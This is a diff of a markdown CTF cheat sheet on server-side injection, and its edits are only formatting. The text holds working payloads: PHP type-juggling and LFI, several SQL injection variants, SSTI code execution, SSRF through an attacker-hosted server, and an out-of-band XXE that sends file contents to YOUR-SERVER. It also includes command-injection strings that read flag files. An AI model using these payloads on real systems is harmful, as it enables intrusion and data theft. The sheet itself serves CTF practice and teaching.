@@ -1,6 +1,7 @@
 # CTF Web - Server-Side Injection Attacks
 
 ## Table of Contents
+
 - [PHP Type Juggling](#php-type-juggling)
 - [PHP File Inclusion / php://filter](#php-file-inclusion--phpfilter)
 - [SQL Injection](#sql-injection)
@@ -43,8 +44,9 @@ For code execution attacks (Ruby/Perl/JS/LaTeX/Prolog injection, PHP preg_replac
 **Pattern:** PHP loose comparison (`==`) performs implicit type conversion, leading to unexpected equality results that bypass authentication and validation checks.
 
 **Comparison table (all `true` with `==`):**
+
 | Comparison | Result | Why |
-|-----------|--------|-----|
+| ----------- | -------- | ----- |
 | `0 == "php"` | `true` | Non-numeric string converts to `0` |
 | `0 == ""` | `true` | Empty string converts to `0` |
 | `"0" == false` | `true` | `"0"` is falsy |
@@ -54,6 +56,7 @@ For code execution attacks (Ruby/Perl/JS/LaTeX/Prolog injection, PHP preg_replac
 | `"0e123" == "0e456"` | `true` | Both parse as `0` in scientific notation |
 
 **Auth bypass with type juggling:**
+
 ```php
 // Vulnerable: if ($input == $password)
 // If $password starts with "0e" followed by digits (MD5 "magic hashes"):
@@ -63,6 +66,7 @@ For code execution attacks (Ruby/Perl/JS/LaTeX/Prolog injection, PHP preg_replac
 ```
 
 **Exploit via JSON type confusion:**
+
 ```bash
 # Send integer 0 instead of string to bypass strcmp/==
 curl -X POST http://target/login \
@@ -72,6 +76,7 @@ curl -X POST http://target/login \
 ```
 
 **Array bypass for strcmp:**
+
 ```bash
 # strcmp(array, string) returns NULL, which == 0 == false
 curl http://target/login -d 'password[]=anything'
@@ -89,6 +94,7 @@ curl http://target/login -d 'password[]=anything'
 **Pattern:** PHP `include`, `require`, `require_once` accept dynamic paths. Combined with `php://filter`, leak source code without execution.
 
 **Basic LFI:**
+
 ```php
 // Vulnerable: include($_GET['page'] . ".php");
 // Exploit: page=../../../../etc/passwd%00  (null byte, PHP < 5.3.4)
@@ -96,6 +102,7 @@ curl http://target/login -d 'password[]=anything'
 ```
 
 **Source code disclosure via php://filter:**
+
 ```bash
 # Base64-encode prevents PHP execution, leaks raw source
 curl "http://target/?page=php://filter/convert.base64-encode/resource=config"
@@ -105,12 +112,14 @@ echo "PD9waHAg..." | base64 -d
 ```
 
 **Filter chains for RCE (PHP >= 7):**
+
 ```bash
 # Chain convert filters to write arbitrary content
 php://filter/convert.iconv.UTF-8.CSISO2022KR|convert.base64-encode|..../resource=php://temp
 ```
 
 **Common LFI targets:**
+
 ```text
 /etc/passwd                          # User enumeration
 /proc/self/environ                   # Environment variables (secrets)
@@ -127,6 +136,7 @@ php://filter/convert.base64-encode/resource=index  # Source code
 ## SQL Injection
 
 ### Backslash Escape Quote Bypass
+
 ```bash
 # Query: SELECT * FROM users WHERE username='$user' AND password='$pass'
 # With username=\ : WHERE username='\' AND password='...'
@@ -135,6 +145,7 @@ curl -X POST http://target/login -d 'username=\&password=UNION SELECT value,2 FR
 ```
 
 ### Hex Encoding for Quote Bypass
+
 ```sql
 SELECT 0x6d656f77;  -- Returns 'meow'
 -- Combined with UNION for SSTI injection:
@@ -142,7 +153,9 @@ username=asd\&password=) union select 1, 0x7b7b73656c662e5f5f696e69745f5f7d7d#
 ```
 
 ### Second-Order SQL Injection
+
 **Pattern (Second Breakfast):** Inject SQL in username during registration, triggers on profile view.
+
 1. Register with malicious username: `' UNION select flag, CURRENT_TIMESTAMP from flags where 'a'='a`
 2. Login normally
 3. View profile → injected SQL executes in query using stored username
@@ -171,6 +184,7 @@ s.post("https://target.com/change-password", data={
 **Key insight:** Second-order SQLi occurs when input is safely stored but later retrieved and used in a new query without escaping. Look for registration→profile update flows, stored preferences used in queries, or any feature that reads back user-controlled data from the database.
 
 ### SQLi LIKE Character Brute-Force
+
 ```python
 password = ""
 for pos in range(length):
@@ -197,6 +211,7 @@ curl -X POST http://target/login -d 'login=admin&password=attacker123'
 ```
 
 **Why it works:**
+
 1. MySQL `VARCHAR(N)` truncates input to N characters on INSERT
 2. MySQL ignores trailing spaces in `=` comparisons (SQL standard PAD SPACE behavior)
 3. `"admin" + 50 spaces + "x"` truncates to `"admin" + spaces` → matches `"admin"`
@@ -205,7 +220,9 @@ curl -X POST http://target/login -d 'login=admin&password=attacker123'
 **Key insight:** MySQL's PAD SPACE collation means `"admin" = "admin     "` evaluates to true. Combined with silent `VARCHAR` truncation, registering with a space-padded username creates a second account that the application treats as the original admin. This bypasses registration duplicate checks that use `WHERE username = ?` (since the padded version isn't an exact match before truncation). Fixed in MySQL 8.0+ with `NO_PAD` collations.
 
 ### SQLi to SSTI Chain
+
 When SQLi result gets rendered in a template:
+
 ```python
 payload = "{{self.__init__.__globals__.__builtins__.__import__('os').popen('/readflag').read()}}"
 hex_payload = '0x' + payload.encode().hex()
@@ -213,23 +230,28 @@ hex_payload = '0x' + payload.encode().hex()
 ```
 
 ### MySQL information_schema.processList Trick
+
 ```sql
 SELECT info FROM information_schema.processList WHERE id=connection_id()
 SELECT substring(info, 315, 579) FROM information_schema.processList WHERE id=connection_id()
 ```
 
 ### WAF Bypass via XML Entity Encoding (Crypto-Cat)
+
 When SQL keywords (`UNION`, `SELECT`) are blocked by a WAF, encode them as XML hex character references. The XML parser decodes entities before the SQL engine processes the query:
+
 ```xml
 <storeId>
   1 &#x55;&#x4e;&#x49;&#x4f;&#x4e; &#x53;&#x45;&#x4c;&#x45;&#x43;&#x54; username &#x46;&#x52;&#x4f;&#x4d; users
 </storeId>
 ```
+
 This decodes to `1 UNION SELECT username FROM users` after XML processing.
 
 **Encoding reference:**
+
 | Keyword | XML Hex Entities |
-|---------|-----------------|
+| --------- | ----------------- |
 | UNION | `&#x55;&#x4e;&#x49;&#x4f;&#x4e;` |
 | SELECT | `&#x53;&#x45;&#x4c;&#x45;&#x43;&#x54;` |
 | FROM | `&#x46;&#x52;&#x4f;&#x4d;` |
@@ -244,6 +266,7 @@ This decodes to `1 UNION SELECT username FROM users` after XML processing.
 **Pattern:** Application extracts EXIF metadata from uploaded images (e.g., Comment, Artist, Description, Copyright) and inserts the values into SQL queries without sanitization. SQL payloads embedded in EXIF fields bypass WAFs that only inspect HTTP request bodies and URL parameters.
 
 **Injecting SQL into EXIF fields:**
+
 ```bash
 # Set EXIF Comment field to SQL payload
 exiftool -Comment="' UNION SELECT password FROM users--" image.jpg
@@ -266,6 +289,7 @@ exiftool -XMP-dc:Description="' UNION SELECT 1,2,3--" image.jpg
 ## SSTI (Server-Side Template Injection)
 
 ### Jinja2 RCE
+
 ```python
 {{self.__init__.__globals__.__builtins__.__import__('os').popen('id').read()}}
 
@@ -280,12 +304,15 @@ exiftool -XMP-dc:Description="' UNION SELECT 1,2,3--" image.jpg
 ```
 
 ### Go Template Injection
+
 ```go
 {{.ReadFile "/flag.txt"}}
 ```
 
 ### EJS Server-Side Template Injection
+
 **Pattern (Checking It Twice):** User input passed to `ejs.render()` in error paths.
+
 ```javascript
 <%- global.process.mainModule.require('./db.js').queryDb('SELECT * FROM table').map(row=>row.col1+row.col2).join(" ") %>
 ```
@@ -363,6 +390,7 @@ ${__import__('os').popen('cat /flag.txt').read()}
 ```
 
 **How it works:**
+
 1. `player.__dict__.update(power_level=9999999)` — modifies object attribute directly via keyword arg (no quotes needed)
 2. `or player.name` — `dict.update()` returns `None` (falsy), so Jinja2 renders `player.name` as output
 3. The attribute change persists across requests in the session
@@ -376,13 +404,16 @@ ${__import__('os').popen('cat /flag.txt').read()}
 ### Host Header SSRF (MireaCTF)
 
 Server-side code uses the HTTP `Host` header to construct internal validation requests:
+
 ```go
 // Vulnerable: uses client-controlled Host header for internal request
 response, err := http.Get("http://" + c.Request.Host + "/validate")
 ```
 
 **Exploitation:**
+
 1. Set up an attacker-controlled server returning the desired response:
+
    ```python
    from flask import Flask
    app = Flask(__name__)
@@ -393,7 +424,9 @@ response, err := http.Get("http://" + c.Request.Host + "/validate")
 
    app.run(host='0.0.0.0', port=5000)
    ```
+
 2. Expose via ngrok or public VPS, then send the request with a spoofed Host header:
+
    ```bash
    curl -H "Host: attacker.ngrok-free.app" https://target/api/secret-object
    ```
@@ -405,6 +438,7 @@ response, err := http.Get("http://" + c.Request.Host + "/validate")
 ---
 
 ### DNS Rebinding for TOCTOU
+
 ```python
 rebind_url = "http://7f000001.external_ip.rbndr.us:5001/flag"
 requests.post(f"{TARGET}/register", json={"url": rebind_url})
@@ -412,7 +446,9 @@ requests.post(f"{TARGET}/trigger", json={"webhook_id": webhook_id})
 ```
 
 ### Curl Redirect Chain Bypass
+
 After `CURLOPT_MAXREDIRS` exceeded, some implementations make one more unvalidated request:
+
 ```c
 case CURLE_TOO_MANY_REDIRECTS:
     curl_easy_getinfo(curl, CURLINFO_REDIRECT_URL, &redirect_url);
@@ -425,6 +461,7 @@ case CURLE_TOO_MANY_REDIRECTS:
 ## XXE (XML External Entity)
 
 ### Basic XXE
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
@@ -432,7 +469,9 @@ case CURLE_TOO_MANY_REDIRECTS:
 ```
 
 ### OOB XXE with External DTD
+
 Host evil.dtd:
+
 ```xml
 <!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/flag.txt">
 <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'https://YOUR-SERVER/flag?b64=%file;'>">
@@ -444,6 +483,7 @@ Host evil.dtd:
 ## Command Injection
 
 ### Newline Bypass
+
 ```bash
 curl -X POST http://target/ --data-urlencode "target=127.0.0.1
 cat flag.txt"
@@ -451,6 +491,7 @@ curl -X POST http://target/ -d "ip=127.0.0.1%0acat%20flag.txt"
 ```
 
 ### Incomplete Blocklist Bypass
+
 When cat/head/less blocked: `sed -n p flag.txt`, `awk '{print}'`, `tac flag.txt`
 Common missed: `;` semicolons, backticks, `$()` substitution
 
@@ -477,9 +518,11 @@ When a service processes images containing barcodes (via zbar/zxing), multiple b
 
 1. **Create valid barcode:** Generate UPC/EAN-13 barcode that passes type validation
 2. **Create injection barcode:** Generate Code128 barcode containing shell metacharacters:
+
    ```
    test", "node": "hi'; cat /flag > /tmp/out; #
    ```
+
 3. **Combine into single image:** `montage valid.png malicious.png -tile 2x1 combined.png`
 4. **Upload:** Scanner reads both barcodes, concatenates values, and passes to a system() call or JSON parser
 
